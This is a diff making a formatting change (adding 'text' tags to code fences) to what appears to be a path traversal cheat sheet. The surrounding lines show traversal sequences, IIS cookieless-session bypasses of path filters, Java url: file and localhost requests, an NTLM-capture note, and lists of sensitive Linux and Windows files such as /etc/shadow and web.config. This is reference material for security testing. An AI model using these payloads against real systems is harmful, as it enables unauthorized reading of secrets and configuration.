@@ -17,7 +17,7 @@ equivalent encodings. Exposes configs, creds, source code.
 
 ### Basic Sequences
 
-```
+```text
 ../    ..\    ..\/
 ```
 
@@ -67,7 +67,7 @@ Triggers NTLM auth to attacker server.
 
 Embed session IDs in URL to bypass path filters:
 
-```
+```text
 /(S(X))/admin/(S(X))/main.aspx
 /WebForm/(S(X))/prot/(S(X))ected/target1.aspx
 ```
@@ -81,7 +81,7 @@ shortscan http://example.org/
 
 ### Java URL Protocol
 
-```
+```text
 url:file:///etc/passwd
 url:http://127.0.0.1:8080
 ```
@@ -90,7 +90,7 @@ url:http://127.0.0.1:8080
 
 ### Linux
 
-```
+```text
 /etc/passwd, /etc/shadow, /etc/hosts
 /proc/self/environ, /proc/version, /proc/cmdline
 /proc/net/arp, /proc/net/tcp
@@ -102,7 +102,7 @@ url:http://127.0.0.1:8080
 
 ### Windows
 
-```
+```text
 C:\Windows\win.ini
 C:\windows\system32\license.rtf
 c:\inetpub\wwwroot\web.config
